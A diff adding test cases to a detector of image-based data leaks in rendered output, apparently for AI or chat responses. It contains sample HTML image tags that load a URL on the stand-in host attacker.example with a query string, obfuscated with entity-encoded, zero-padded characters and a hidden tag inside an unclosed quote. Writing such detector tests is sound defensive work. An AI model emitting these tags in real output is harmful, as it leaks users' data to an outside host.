@@ -244,6 +244,10 @@ describe('output image leak: HTML images', () => {
     expect(flags('<img src="https&#58//attacker.example/p.png?q=1">')).toBe(true); // no `;`
     expect(flags('<img src="https:&#47&#47attacker.example/p.png?q=1">')).toBe(true);
     expect(flags('<img src="https://attacker.example/p.png&#63;q=1">')).toBe(true);
+    // A browser takes any number of leading zeros.
+    expect(flags('<img src="https://attacker.example/p&#00000063;q=1">')).toBe(true);
+    expect(flags('<img src="https://attacker.example/p&#x000003f;q=1">')).toBe(true);
+    expect(flags('<img srcset="https://attacker.example/p&#00000063;q=1">')).toBe(true);
   });
   it('flags a tag hidden inside another tag’s unclosed quote', () => {
     expect(flags('<img alt="x <img src=https://attacker.example/p.png?q=1>')).toBe(true);
